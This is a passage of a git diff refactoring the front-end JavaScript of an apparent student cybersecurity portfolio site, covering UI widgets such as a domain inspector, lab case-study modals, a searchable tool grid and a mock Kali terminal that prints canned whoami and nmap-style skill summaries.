-        ctx.fill();
-
-        for (let j = i + 1; j < particles.length; j++) {
-          const p2 = particles[j];
-          const d2 = Math.hypot(p.x - p2.x, p.y - p2.y);
-          if (d2 < 115) {
-            const alpha = (1 - d2 / 115) * (isLight ? 0.08 : 0.11);
-            ctx.beginPath();
-            ctx.moveTo(p.x, p.y);
-            ctx.lineTo(p2.x, p2.y);
-            ctx.strokeStyle = `rgba(185, 138, 61, ${alpha.toFixed(3)})`;
-            ctx.lineWidth = 0.65;
-            ctx.stroke();
-          }
-        }
-      }
-      requestAnimationFrame(drawCanvas);
-    }
-    requestAnimationFrame(drawCanvas);
   }
+  renderSocFeed();
 
-  // =========================================================================
-  // 9. Spotlight Card Cursor Glow & Magnetic Targets (Pure 2D)
-  // =========================================================================
-  if (canHoverDesktop) {
-    document.querySelectorAll('.spotlight-card').forEach((card) => {
-      card.addEventListener('mousemove', (e) => {
-        const rect = card.getBoundingClientRect();
-        card.style.setProperty('--mouse-x', `${e.clientX - rect.left}px`);
-        card.style.setProperty('--mouse-y', `${e.clientY - rect.top}px`);
-      });
-      card.addEventListener('mouseleave', () => {
-        card.style.setProperty('--mouse-x', '-500px');
-        card.style.setProperty('--mouse-y', '-500px');
-      });
-    });
+  window.setInterval(() => {
+    if (!socStreamLive) return;
+    socOffset = (socOffset + 1) % SOC_EVENTS.length;
+    renderSocFeed();
+  }, 4200);
 
-    document.querySelectorAll('.magnetic-target').forEach((el) => {
-      el.addEventListener('mousemove', (e) => {
-        const rect = el.getBoundingClientRect();
-        const dx = (e.clientX - (rect.left + rect.width / 2)) * 0.2;
-        const dy = (e.clientY - (rect.top + rect.height / 2)) * 0.2;
-        el.style.transform = `translate3d(${dx.toFixed(1)}px, ${dy.toFixed(1)}px, 0)`;
-      });
-      el.addEventListener('mouseleave', () => {
-        el.style.transform = '';
-      });
-    });
-  }
-
-  // =========================================================================
-  // 10. Scroll Progress, Header State, Chapter Rail & Editorial Veil
-  // =========================================================================
-  const progressBar = document.getElementById('progressBar');
-  const navbar = document.getElementById('navbar');
-  const glow1 = document.getElementById('glow1');
-  const glow2 = document.getElementById('glow2');
-  const transitionVeil = document.getElementById('transitionVeil');
-  const chapterIds = ['hero', 'telemetry', 'domains', 'labs', 'arsenal', 'contact'];
-  const navItems = Array.from(document.querySelectorAll('.nav-item'));
-  const railPips = Array.from(document.querySelectorAll('.rail-pip'));
-  const railPrevBtn = document.getElementById('railPrevBtn');
-  const railNextBtn = document.getElementById('railNextBtn');
-  let activeChapterIdx = 0;
-
-  function jumpToChapter(id) {
-    const targetEl = document.getElementById(id);
-    if (!targetEl) return;
+  socStreamToggle?.addEventListener('click', () => {
     soundEngine.playClick();
-
-    if (transitionVeil && !prefersReducedMotion) {
-      transitionVeil.classList.add('is-active');
-      window.setTimeout(() => {
-        targetEl.scrollIntoView({ behavior: 'smooth' });
-        window.setTimeout(() => transitionVeil.classList.remove('is-active'), 420);
-      }, 80);
-    } else {
-      targetEl.scrollIntoView({ behavior: 'smooth' });
-    }
-  }
-
-  document.querySelectorAll('[data-chapter-jump], .nav-item').forEach((link) => {
-    link.addEventListener('click', (e) => {
-      const id = link.getAttribute('data-chapter-jump') || link.getAttribute('data-chapter');
-      if (id) {
-        e.preventDefault();
-        jumpToChapter(id);
-      }
-    });
+    socStreamLive = !socStreamLive;
+    socStreamToggle.classList.toggle('is-live', socStreamLive);
+    if (socStreamToggleLabel) socStreamToggleLabel.textContent = socStreamLive ? 'LIVE FEED' : 'PAUSED';
   });
-
-  railPips.forEach((pip) => {
-    pip.addEventListener('click', () => {
-      const id = pip.getAttribute('data-rail-target');
-      if (id) jumpToChapter(id);
-    });
-  });
-
-  railPrevBtn?.addEventListener('click', () => {
-    if (activeChapterIdx > 0) jumpToChapter(chapterIds[activeChapterIdx - 1]);
-  });
-
-  railNextBtn?.addEventListener('click', () => {
-    if (activeChapterIdx < chapterIds.length - 1) jumpToChapter(chapterIds[activeChapterIdx + 1]);
-  });
-
-  function onScrollUpdate() {
-    const y = window.scrollY;
-    const docHeight = document.documentElement.scrollHeight - window.innerHeight;
-    if (progressBar && docHeight > 0) {
-      progressBar.style.width = `${Math.min(100, (y / docHeight) * 100)}%`;
-    }
-    navbar?.classList.toggle('is-scrolled', y > 40);
-    if (glow1) glow1.style.transform = `translate3d(0, ${y * -0.08}px, 0)`;
-    if (glow2) glow2.style.transform = `translate3d(0, ${y * 0.06}px, 0)`;
-
-    const probe = y + window.innerHeight * 0.38;
-    let foundIdx = 0;
-    for (let i = chapterIds.length - 1; i >= 0; i--) {
-      const sec = document.getElementById(chapterIds[i]);
-      if (sec && sec.offsetTop <= probe) {
-        foundIdx = i;
-        break;
-      }
-    }
-    activeChapterIdx = foundIdx;
-    const activeId = chapterIds[foundIdx];
-
-    navItems.forEach((item) => {
-      item.classList.toggle('active', item.getAttribute('data-chapter') === activeId);
-    });
-    railPips.forEach((pip) => {
-      pip.classList.toggle('is-active', pip.getAttribute('data-rail-target') === activeId);
-    });
-    if (railPrevBtn) railPrevBtn.disabled = foundIdx === 0;
-    if (railNextBtn) railNextBtn.disabled = foundIdx === chapterIds.length - 1;
-  }
-
-  window.addEventListener('scroll', onScrollUpdate, { passive: true });
-  onScrollUpdate();
-
-  // Scroll Help Popover & Mobile Menu
-  const scrollHelpBtn = document.getElementById('scrollHelpBtn');
-  const scrollHelpPopover = document.getElementById('scrollHelpPopover');
-  const scrollHelpClose = document.getElementById('scrollHelpClose');
-
-  scrollHelpBtn?.addEventListener('click', () => {
-    soundEngine.playClick();
-    if (!scrollHelpPopover) return;
-    const isHidden = scrollHelpPopover.hasAttribute('hidden');
-    if (isHidden) {
-      scrollHelpPopover.removeAttribute('hidden');
-      scrollHelpBtn.setAttribute('aria-expanded', 'true');
-    } else {
-      scrollHelpPopover.setAttribute('hidden', '');
-      scrollHelpBtn.setAttribute('aria-expanded', 'false');
-    }
-  });
-
-  scrollHelpClose?.addEventListener('click', () => {
-    scrollHelpPopover?.setAttribute('hidden', '');
-    scrollHelpBtn?.setAttribute('aria-expanded', 'false');
-  });
-
-  const menuToggle = document.getElementById('menuToggle');
-  const navLinks = document.getElementById('navLinks');
-  menuToggle?.addEventListener('click', () => {
-    soundEngine.playClick();
-    const isOpen = navLinks?.classList.toggle('open');
-    menuToggle.setAttribute('aria-expanded', String(Boolean(isOpen)));
-  });
-  navLinks?.querySelectorAll('a').forEach((link) => {
-    link.addEventListener('click', () => {
-      navLinks.classList.remove('open');
-      menuToggle?.setAttribute('aria-expanded', 'false');
-    });
-  });
-
-  // Scroll Reveal Observer
-  const revealEls = document.querySelectorAll('.reveal');
-  if ('IntersectionObserver' in window && !prefersReducedMotion) {
-    const observer = new IntersectionObserver(
-      (entries, obs) => {
-        entries.forEach((entry) => {
-          if (entry.isIntersecting) {
-            entry.target.classList.add('revealed');
-            obs.unobserve(entry.target);
-          }
-        });
-      },
-      { threshold: 0.08, rootMargin: '0px 0px -32px 0px' }
-    );
-    revealEls.forEach((el) => observer.observe(el));
-  } else {
-    revealEls.forEach((el) => el.classList.add('revealed'));
-  }
 
   // =========================================================================
-  // 11. Five Security Domains Interactive Inspector
+  // 9. Act 03: Five Security Domains + Attacker/Defender Lens
   // =========================================================================
-  const domainRows = document.querySelectorAll('#domainsList .hairline-row');
-  const domCode = document.getElementById('domainInspectorCode');
-  const domBadge = document.getElementById('domainInspectorBadge');
-  const domTitle = document.getElementById('domainInspectorTitle');
-  const domSummary = document.getElementById('domainInspectorSummary');
-  const domSignals = document.getElementById('domainInspectorSignals');
-  const domTools = document.getElementById('domainInspectorTools');
+  let activeDomainIdx = 0;
+  let activePersp = 'defender';
+  window.__epgActiveDomain = 0;
 
-  function selectDomain(idx) {
-    const data = DOMAINS_DETAIL[idx];
-    if (!data) return;
-    domainRows.forEach((row) => {
-      row.classList.toggle('is-focused-domain', Number(row.getAttribute('data-domain-idx')) === idx);
+  const domainCode = document.getElementById('domainCode');
+  const domainTitle = document.getElementById('domainTitle');
+  const domainSummary = document.getElementById('domainSummary');
+  const domainTraceLabel = document.getElementById('domainTraceLabel');
+  const domainTraceCode = document.getElementById('domainTraceCode');
+  const domainSignals = document.getElementById('domainSignals');
+  const domainTools = document.getElementById('domainTools');
+
+  function renderDomain(idx) {
+    activeDomainIdx = idx;
+    window.__epgActiveDomain = idx;
+    const d = DOMAINS_DETAIL[idx];
+    if (!d) return;
+
+    document.querySelectorAll('#domainsList .domain-row').forEach((row) => {
+      row.classList.toggle('is-active', Number(row.getAttribute('data-domain-idx')) === idx);
     });
-    if (domCode) domCode.textContent = data.code;
-    if (domBadge) domBadge.textContent = data.badge;
-    if (domTitle) domTitle.textContent = data.title;
-    if (domSummary) domSummary.textContent = data.summary;
-    if (domSignals) {
-      domSignals.innerHTML = '';
-      data.signals.forEach((sig) => {
+    if (domainCode) domainCode.textContent = d.code;
+    if (domainTitle) domainTitle.textContent = d.title;
+    if (domainSummary) domainSummary.textContent = d.summary;
+
+    const isDef = activePersp === 'defender';
+    if (domainTraceLabel) domainTraceLabel.textContent = isDef ? d.defenderLabel : d.attackerLabel;
+    if (domainTraceCode) domainTraceCode.textContent = isDef ? d.defenderTrace : d.attackerTrace;
+
+    if (domainSignals) {
+      domainSignals.innerHTML = '';
+      d.signals.forEach((s) => {
         const li = document.createElement('li');
-        li.textContent = sig;
-        domSignals.appendChild(li);
+        li.textContent = s;
+        domainSignals.appendChild(li);
       });
     }
-    if (domTools) {
-      domTools.innerHTML = '';
-      data.tools.forEach((tool) => {
+    if (domainTools) {
+      domainTools.innerHTML = '';
+      d.tools.forEach((t) => {
         const span = document.createElement('span');
-        span.className = 'tool-pill';
-        span.textContent = tool;
-        domTools.appendChild(span);
+        span.className = 'tool-cell';
+        span.textContent = t;
+        domainTools.appendChild(span);
       });
     }
   }
+  renderDomain(0);
 
-  domainRows.forEach((row) => {
+  document.querySelectorAll('#domainsList .domain-row').forEach((row) => {
     const idx = Number(row.getAttribute('data-domain-idx'));
-    row.addEventListener('mouseenter', () => {
-      soundEngine.playHover();
-      selectDomain(idx);
-    });
     row.addEventListener('click', () => {
       soundEngine.playClick();
-      selectDomain(idx);
+      renderDomain(idx);
     });
-    row.addEventListener('keydown', (e) => {
-      if (e.key === 'Enter' || e.key === ' ') {
-        e.preventDefault();
-        soundEngine.playClick();
-        selectDomain(idx);
-      }
+    row.addEventListener('mouseenter', () => {
+      soundEngine.playHover();
+      renderDomain(idx);
     });
   });
 
-  // =========================================================================
-  // 12. Security Labs Filter & Case Study / Core Dump Modals
-  // =========================================================================
-  const labFilterBtns = document.querySelectorAll('#labFilterRow .editorial-chip');
-  const labCards = document.querySelectorAll('#labsGrid .project-card');
-
-  labFilterBtns.forEach((btn) => {
+  document.querySelectorAll('[data-persp]').forEach((btn) => {
     btn.addEventListener('click', () => {
       soundEngine.playClick();
-      labFilterBtns.forEach((b) => b.classList.remove('is-selected'));
-      btn.classList.add('is-selected');
-      const filter = btn.getAttribute('data-filter');
-
-      labCards.forEach((card) => {
-        const cat = card.getAttribute('data-category');
-        if (filter === 'All' || cat === filter) {
-          card.classList.remove('is-hidden');
-        } else {
-          card.classList.add('is-hidden');
-        }
-      });
+      activePersp = btn.getAttribute('data-persp') || 'defender';
+      document.querySelectorAll('[data-persp]').forEach((b) => b.classList.remove('is-active'));
+      btn.classList.add('is-active');
+      renderDomain(activeDomainIdx);
     });
   });
 
-  const detailModalBackdrop = document.getElementById('detailModalBackdrop');
-  const modalCloseBtn = document.getElementById('modalCloseBtn');
+  // =========================================================================
+  // 10. Act 04: Labs Ledger & Slide-Over Case Study Dossier
+  // =========================================================================
+  const labsGrid = document.getElementById('labsGrid');
+  function renderLabs(filter = 'All') {
+    if (!labsGrid) return;
+    labsGrid.innerHTML = '';
+    LAB_PROJECTS.forEach((lab) => {
+      const btn = document.createElement('button');
+      btn.type = 'button';
+      btn.className = `lab-row hoverable ${filter !== 'All' && lab.category !== filter ? 'is-hidden' : ''}`;
+      btn.setAttribute('data-lab-id', lab.id);
+      btn.innerHTML = `
+        <span class="lab-row__idx"></span>
+        <div>
+          <span class="lab-row__cat"></span>
+          <h3 class="lab-row__title"></h3>
+          <p class="lab-row__sum"></p>
+        </div>
+        <div class="lab-row__pipeline"></div>
+        <span class="lab-row__cta">OPEN DOSSIER ↗</span>
+      `;
+      btn.querySelector('.lab-row__idx').textContent = lab.num;
+      btn.querySelector('.lab-row__cat').textContent = `${lab.category.toUpperCase()} · ${lab.year}`;
+      btn.querySelector('.lab-row__title').textContent = lab.title;
+      btn.querySelector('.lab-row__sum').textContent = lab.summary;
+      btn.querySelector('.lab-row__pipeline').textContent = lab.pipeline;
+      btn.addEventListener('click', () => openLabDossier(lab.id));
+      labsGrid.appendChild(btn);
+    });
+  }
+  renderLabs('All');
+
+  document.querySelectorAll('#labFilterRow .filter-tab').forEach((tab) => {
+    tab.addEventListener('click', () => {
+      soundEngine.playClick();
+      document.querySelectorAll('#labFilterRow .filter-tab').forEach((t) => t.classList.remove('is-active'));
+      tab.classList.add('is-active');
+      renderLabs(tab.getAttribute('data-filter') || 'All');
+    });
+  });
+
+  const dossierBackdrop = document.getElementById('detailModalBackdrop');
   const modalKicker = document.getElementById('modalKicker');
   const modalTitle = document.getElementById('modalTitle');
   const modalBody = document.getElementById('modalBody');
+  const modalCloseBtn = document.getElementById('modalCloseBtn');
 
-  function closeDetailModal() {
-    detailModalBackdrop?.setAttribute('hidden', '');
+  function closeDossier() {
+    dossierBackdrop?.setAttribute('hidden', '');
   }
 
-  function openLabModal(labId) {
-    const lab = LAB_PROJECTS.find((p) => p.id === labId);
-    if (!lab || !detailModalBackdrop || !modalKicker || !modalTitle || !modalBody) return;
+  function openLabDossier(id) {
+    const lab = LAB_PROJECTS.find((p) => p.id === id);
+    if (!lab || !dossierBackdrop || !modalKicker || !modalTitle || !modalBody) return;
     soundEngine.playClick();
-    modalKicker.textContent = `${lab.category} · ${lab.year}`;
+    modalKicker.textContent = `${lab.category.toUpperCase()} // ${lab.year}`;
     modalTitle.textContent = lab.title;
-
     modalBody.innerHTML = '';
-    const sum = document.createElement('p');
-    sum.className = 'modal-summary';
-    sum.textContent = lab.summary;
-    modalBody.appendChild(sum);
 
-    const h4 = document.createElement('h4');
-    h4.textContent = 'Key Takeaways';
-    modalBody.appendChild(h4);
+    const p = document.createElement('p');
+    p.textContent = lab.summary;
+    modalBody.appendChild(p);
+
+    const hPipe = document.createElement('h4');
+    hPipe.textContent = 'ARCHITECTURE PIPELINE';
+    modalBody.appendChild(hPipe);
+
+    const pipeBox = document.createElement('div');
+    pipeBox.className = 'modal-code-box';
+    pipeBox.textContent = lab.pipeline;
+    modalBody.appendChild(pipeBox);
+
+    const hKey = document.createElement('h4');
+    hKey.textContent = 'KEY TAKEAWAYS';
+    modalBody.appendChild(hKey);
 
     const ul = document.createElement('ul');
-    ul.className = 'modal-list';
     lab.highlights.forEach((item) => {
       const li = document.createElement('li');
       li.textContent = item;
@@ -1258,133 +1203,108 @@ document.addEventListener('DOMContentLoaded', () => {
     });
     modalBody.appendChild(ul);
 
-    const h4Stack = document.createElement('h4');
-    h4Stack.textContent = 'Tooling & Stack';
-    modalBody.appendChild(h4Stack);
+    const hStack = document.createElement('h4');
+    hStack.textContent = 'TOOLING & STACK';
+    modalBody.appendChild(hStack);
 
-    const stackWrap = document.createElement('div');
-    stackWrap.className = 'arsenal-tags-wrap';
+    const row = document.createElement('div');
+    row.className = 'domain-tools-row';
     lab.stack.forEach((tech) => {
-      const pill = document.createElement('span');
-      pill.className = 'tool-pill';
-      pill.textContent = tech;
-      stackWrap.appendChild(pill);
+      const s = document.createElement('span');
+      s.className = 'tool-cell';
+      s.textContent = tech;
+      row.appendChild(s);
     });
-    modalBody.appendChild(stackWrap);
+    modalBody.appendChild(row);
 
-    detailModalBackdrop.removeAttribute('hidden');
+    dossierBackdrop.removeAttribute('hidden');
   }
 
-  function openDumpModal(dumpId) {
-    const dump = CORE_DUMP_ENTRIES.find((d) => d.id === dumpId);
-    if (!dump || !detailModalBackdrop || !modalKicker || !modalTitle || !modalBody) return;
+  function openDumpDossier(id) {
+    const dump = CORE_DUMP_ENTRIES.find((d) => d.id === id);
+    if (!dump || !dossierBackdrop || !modalKicker || !modalTitle || !modalBody) return;
     soundEngine.playClick();
     modalKicker.textContent = `${dump.code} · ${dump.readTime}`;
     modalTitle.textContent = dump.title;
-
     modalBody.innerHTML = '';
-    const prose = document.createElement('div');
-    prose.className = 'modal-prose';
+
     dump.content.forEach((para) => {
       const p = document.createElement('p');
       p.textContent = para;
-      prose.appendChild(p);
+      modalBody.appendChild(p);
     });
-    modalBody.appendChild(prose);
 
-    const h4 = document.createElement('h4');
-    h4.textContent = 'Analyst Commands';
-    modalBody.appendChild(h4);
+    const hCmd = document.createElement('h4');
+    hCmd.textContent = 'ANALYST COMMANDS';
+    modalBody.appendChild(hCmd);
 
-    const codeBox = document.createElement('div');
-    codeBox.className = 'modal-code-box';
+    const box = document.createElement('div');
+    box.className = 'modal-code-box';
     dump.commands.forEach((cmd) => {
       const row = document.createElement('div');
       row.className = 'modal-cmd-row';
-
       const code = document.createElement('code');
       code.textContent = `$ ${cmd}`;
-      row.appendChild(code);
-
       const copyBtn = document.createElement('button');
       copyBtn.type = 'button';
-      copyBtn.className = 'modal-cmd-copy hoverable';
-      copyBtn.textContent = 'Copy';
+      copyBtn.className = 'chrome-btn hoverable';
+      copyBtn.textContent = 'COPY';
       copyBtn.addEventListener('click', () => copyText(cmd, copyBtn));
+      row.appendChild(code);
       row.appendChild(copyBtn);
-
-      codeBox.appendChild(row);
+      box.appendChild(row);
     });
-    modalBody.appendChild(codeBox);
+    modalBody.appendChild(box);
 
-    detailModalBackdrop.removeAttribute('hidden');
+    dossierBackdrop.removeAttribute('hidden');
   }
 
-  labCards.forEach((card) => {
-    card.addEventListener('click', () => {
-      const id = card.getAttribute('data-lab-id');
-      if (id) openLabModal(id);
-    });
-  });
-
-  document.querySelectorAll('#coreDumpList .editorial-lab-row').forEach((row) => {
-    const open = () => {
-      const id = row.getAttribute('data-dump-id');
-      if (id) openDumpModal(id);
-    };
-    row.addEventListener('click', open);
-    row.addEventListener('keydown', (e) => {
-      if (e.key === 'Enter' || e.key === ' ') {
-        e.preventDefault();
-        open();
-      }
-    });
-  });
-
-  modalCloseBtn?.addEventListener('click', () => {
-    soundEngine.playClick();
-    closeDetailModal();
-  });
-  detailModalBackdrop?.addEventListener('click', (e) => {
-    if (e.target === detailModalBackdrop) closeDetailModal();
+  modalCloseBtn?.addEventListener('click', closeDossier);
+  dossierBackdrop?.addEventListener('click', (e) => {
+    if (e.target === dossierBackdrop) closeDossier();
   });
 
   // =========================================================================
-  // 13. Defense Arsenal Zone Filter & Live Tool Inspector
+  // 11. Act 05: Searchable 27-Tool Tactical Matrix & Core Dumps
   // =========================================================================
-  const arsenalTabs = document.querySelectorAll('#arsenalZoneTabs .editorial-chip');
   const arsenalToolsGrid = document.getElementById('arsenalToolsGrid');
   const arsenalGroupLabel = document.getElementById('arsenalGroupLabel');
   const arsenalHoverCaption = document.getElementById('arsenalHoverCaption');
+  const arsenalSearchInput = document.getElementById('arsenalSearchInput');
+  let activeZone = 'All';
 
-  function renderArsenalZone(zoneName) {
+  function renderArsenal() {
     if (!arsenalToolsGrid || !arsenalGroupLabel || !arsenalHoverCaption) return;
+    const query = (arsenalSearchInput?.value || '').trim().toLowerCase();
     arsenalToolsGrid.innerHTML = '';
 
-    let items = [];
-    if (zoneName === 'All') {
-      arsenalGroupLabel.textContent = 'COMPLETE CYBERSECURITY ARSENAL // 27 TOOLS';
-      arsenalHoverCaption.textContent =
-        'All 27 defensive, offensive, forensics & systems tools — hover or tap any pill to inspect its role.';
-      SKILL_GROUPS.forEach((g) => {
-        g.items.forEach((item) => items.push({ ...item, group: g.category }));
+    const items = [];
+    SKILL_GROUPS.forEach((g) => {
+      if (activeZone !== 'All' && g.category !== activeZone) return;
+      g.items.forEach((it) => {
+        if (!query || it.name.toLowerCase().includes(query) || it.role.toLowerCase().includes(query)) {
+          items.push({ ...it, group: g.category });
+        }
       });
-    } else {
-      const group = SKILL_GROUPS.find((g) => g.category === zoneName) || SKILL_GROUPS[0];
-      arsenalGroupLabel.textContent = `${group.category.toUpperCase()} // LIVE INSPECTOR`;
-      arsenalHoverCaption.textContent = `${group.subtitle} — hover or tap any tool to inspect its operational role.`;
-      items = group.items.map((item) => ({ ...item, group: group.category }));
+    });
+
+    arsenalGroupLabel.textContent = `${activeZone.toUpperCase()} // ${items.length} TOOLS`;
+    if (items.length === 0) {
+      arsenalHoverCaption.textContent = `No tools matched "${query}".`;
+      return;
     }
 
     items.forEach((item) => {
       const btn = document.createElement('button');
       btn.type = 'button';
-      btn.className = 'tool-pill hoverable';
-      btn.textContent = item.name;
+      btn.className = 'tool-tile hoverable';
+      btn.innerHTML = `<span class="tool-tile__name"></span><span class="tool-tile__cat"></span>`;
+      btn.children[0].textContent = item.name;
+      btn.children[1].textContent = item.group;
       const inspect = () => {
-        arsenalToolsGrid.querySelectorAll('.tool-pill').forEach((p) => p.classList.remove('is-active'));
+        arsenalToolsGrid.querySelectorAll('.tool-tile').forEach((t) => t.classList.remove('is-active'));
         btn.classList.add('is-active');
-        arsenalHoverCaption.textContent = `${item.name} (${item.group}) — ${item.role}`;
+        arsenalHoverCaption.textContent = `${item.name} — ${item.role}`;
       };
       btn.addEventListener('mouseenter', () => {
         soundEngine.playHover();
@@ -1397,34 +1317,64 @@ document.addEventListener('DOMContentLoaded', () => {
       arsenalToolsGrid.appendChild(btn);
     });
   }
+  renderArsenal();
 
-  arsenalTabs.forEach((tab) => {
+  document.querySelectorAll('#arsenalZoneTabs .filter-tab').forEach((tab) => {
     tab.addEventListener('click', () => {
       soundEngine.playClick();
-      arsenalTabs.forEach((t) => t.classList.remove('is-selected'));
-      tab.classList.add('is-selected');
-      renderArsenalZone(tab.getAttribute('data-zone') || 'Network & Recon');
+      document.querySelectorAll('#arsenalZoneTabs .filter-tab').forEach((t) => t.classList.remove('is-active'));
+      tab.classList.add('is-active');
+      activeZone = tab.getAttribute('data-zone') || 'All';
+      renderArsenal();
     });
   });
-  renderArsenalZone('Network & Recon');
+  arsenalSearchInput?.addEventListener('input', renderArsenal);
+
+  const coreDumpList = document.getElementById('coreDumpList');
+  if (coreDumpList) {
+    CORE_DUMP_ENTRIES.forEach((dump) => {
+      const row = document.createElement('article');
+      row.className = 'dump-row hoverable';
+      row.setAttribute('data-dump-id', dump.id);
+      row.tabIndex = 0;
+      row.innerHTML = `
+        <div>
+          <span class="dump-row__code"></span>
+          <h3 class="dump-row__title"></h3>
+          <p class="dump-row__excerpt"></p>
+        </div>
+        <span class="dump-row__meta"></span>
+      `;
+      row.querySelector('.dump-row__code').textContent = dump.code;
+      row.querySelector('.dump-row__title').textContent = dump.title;
+      row.querySelector('.dump-row__excerpt').textContent = dump.excerpt;
+      row.querySelector('.dump-row__meta').textContent = `${dump.readTime} ↗`;
+      row.addEventListener('click', () => openDumpDossier(dump.id));
+      row.addEventListener('keydown', (e) => {
+        if (e.key === 'Enter' || e.key === ' ') {
+          e.preventDefault();
+          openDumpDossier(dump.id);
+        }
+      });
+      coreDumpList.appendChild(row);
+    });
+  }
 
   // =========================================================================
-  // 14. Bento Terminal & Slide-Up Kali Drawer (Shared Command Engine)
+  // 12. Interactive Shell (Ops Terminal + Slide-Up Drawer)
   // =========================================================================
   const terminalOutput = document.getElementById('terminalOutput');
   const terminalInput = document.getElementById('terminalInput');
   const terminalSubmitBtn = document.getElementById('terminalSubmitBtn');
-  const termTabBtns = document.querySelectorAll('.term-tab-btn');
 
-  const BENTO_TABS = {
+  const TABS_OUT = {
     profile: `<div class="term-line"><span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd">whoami --verbose</span></div>
 <div class="term-response text-gold">
   [IDENTITY] : ${PROFILE.name} (@${PROFILE.handle})<br />
   [COLLEGE]  : ${PROFILE.institution}<br />
   [FOCUS]    : SOC Triage · Network Forensics · VAPT · DFIR · AppSec<br />
-  [ENV]      : ${PROFILE.osPrimary} + ${PROFILE.osSecondary}<br />
-  [LOCATION] : ${PROFILE.location} (${PROFILE.timezone})<br />
-  [STATUS]   : ${PROFILE.availability}
+  [OS_SETUP] : ${PROFILE.osPrimary} + ${PROFILE.osSecondary}<br />
+  [LOCATION] : ${PROFILE.location} (${PROFILE.timezone})
 </div>`,
     nmap: `<div class="term-line"><span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd">nmap -sV ebenezer-paul.sec</span></div>
 <div class="term-response">
@@ -1437,198 +1387,131 @@ document.addEventListener('DOMContentLoaded', () => {
 </div>`,
     telemetry: `<div class="term-line"><span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd">uname -a</span></div>
 <div class="term-response text-ok">
-  Linux kali-hyprland 6.11.2-kali-amd64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux<br />
-  Compositor : Hyprland (Wayland Tiling) | Dual-Boot : Windows 11<br />
-  Posture &nbsp;&nbsp;&nbsp;: Practical lab hours, PCAP forensics &amp; SIEM rule tuning
+  Linux kali-hyprland 6.11.2-kali-amd64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux (Dual-Boot: Windows 11)
 </div>`,
     contact: `<div class="term-line"><span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd">netstat --direct-reach</span></div>
 <div class="term-response">
   &gt; Email &nbsp;&nbsp;&nbsp;: ${PROFILE.email}<br />
-  &gt; Phone &nbsp;&nbsp;&nbsp;: ${PROFILE.phone} (Voice &amp; WhatsApp)<br />
+  &gt; Phone &nbsp;&nbsp;&nbsp;: ${PROFILE.phone}<br />
   &gt; GitHub &nbsp;&nbsp;: ${PROFILE.github}<br />
   &gt; LinkedIn : ${PROFILE.linkedin}
 </div>`,
   };
 
-  termTabBtns.forEach((btn) => {
-    btn.addEventListener('click', () => {
+  document.querySelectorAll('.tab-cmd').forEach((tab) => {
+    tab.addEventListener('click', () => {
       soundEngine.playClick();
-      termTabBtns.forEach((b) => b.classList.remove('active'));
-      btn.classList.add('active');
-      const key = btn.getAttribute('data-tab');
-      if (key && BENTO_TABS[key] && terminalOutput) {
-        terminalOutput.innerHTML = BENTO_TABS[key];
-        terminalOutput.scrollTop = terminalOutput.scrollHeight;
+      document.querySelectorAll('.tab-cmd').forEach((t) => t.classList.remove('is-active'));
+      tab.classList.add('is-active');
+      const key = tab.getAttribute('data-tab');
+      if (key && TABS_OUT[key] && terminalOutput) {
+        terminalOutput.innerHTML = TABS_OUT[key];
       }
     });
   });
 
-  function getCommandLines(rawCmd) {
-    const lower = rawCmd.trim().toLowerCase();
-    if (lower === 'help') {
+  function getShellOutput(cmd) {
+    const low = cmd.trim().toLowerCase();
+    if (low === 'help') {
       return [
-        { kind: 'accent', text: 'Available commands:' },
-        { kind: 'out', text: '  whoami              - Profile, college, OS setup & availability' },
-        { kind: 'out', text: '  nmap                - Simulated security focus & open skill ports scan' },
-        { kind: 'out', text: '  cat skills.txt      - Print complete 27-tool cybersecurity arsenal' },
-        { kind: 'out', text: '  cat projects.json   - Output engineered security labs JSON' },
-        { kind: 'out', text: '  uname -a            - Kali Hyprland + Windows dual-boot telemetry' },
-        { kind: 'out', text: '  phone | email       - Direct contact coordinates' },
-        { kind: 'out', text: '  theme <light|dark>  - Switch Swiss-Grid Light / Obsidian Dark theme' },
-        { kind: 'out', text: '  jazz <on|off>       - Toggle ambient lo-fi jazz audio' },
-        { kind: 'out', text: '  clear | exit        - Clear buffer or close terminal drawer' },
+        { kind: 'accent', text: 'Commands: whoami | nmap | cat skills.txt | cat projects.json | uname -a | theme light/dark | clear | exit' },
       ];
     }
-    if (lower === 'whoami') {
+    if (low === 'whoami') {
       return [
-        { kind: 'accent', text: `${PROFILE.name} (@${PROFILE.handle})` },
-        { kind: 'out', text: `Role     : ${PROFILE.headline}` },
-        { kind: 'out', text: `College  : ${PROFILE.institution}` },
-        { kind: 'out', text: `Location : ${PROFILE.location} (${PROFILE.timezone})` },
-        { kind: 'out', text: `OS       : ${PROFILE.osPrimary} + ${PROFILE.osSecondary}` },
-        { kind: 'out', text: `Email    : ${PROFILE.email}` },
-        { kind: 'accent', text: `Status   : ${PROFILE.availability}` },
+        { kind: 'accent', text: `${PROFILE.name} (@${PROFILE.handle}) — ${PROFILE.headline}` },
+        { kind: 'out', text: `${PROFILE.institution} | ${PROFILE.osPrimary} + ${PROFILE.osSecondary}` },
+        { kind: 'out', text: `Email: ${PROFILE.email} | Phone: ${PROFILE.phone}` },
       ];
     }
-    if (lower.startsWith('nmap')) {
+    if (low.startsWith('nmap')) {
       return [
-        { kind: 'accent', text: 'Starting Nmap 7.95 ( https://nmap.org ) at IST' },
-        { kind: 'out', text: 'Nmap scan report for ebenezer-paul.sec (127.0.0.1)' },
-        { kind: 'out', text: 'PORT     STATE SERVICE         FOCUS_AREA' },
-        { kind: 'out', text: '22/tcp   open  ssh-hardening   Kali Hyprland & Dual-Boot Ops' },
-        { kind: 'out', text: '80/tcp   open  appsec-http     OWASP Top-10 / Burp Suite / FFUF' },
-        { kind: 'out', text: '443/tcp  open  net-sec-tls     Wireshark / tshark / Wi-Fi Audit' },
-        { kind: 'out', text: '514/udp  open  soc-syslog      Splunk / Wazuh / Sysmon Triage' },
-        { kind: 'out', text: '8080/tcp open  dfir-forensics  Autopsy / Volatility / Memory Lab' },
-        { kind: 'accent', text: 'Nmap done: 1 IP address (1 host up) — ready for Security Analyst internships.' },
+        { kind: 'accent', text: 'Nmap scan report for ebenezer-paul.sec (127.0.0.1)' },
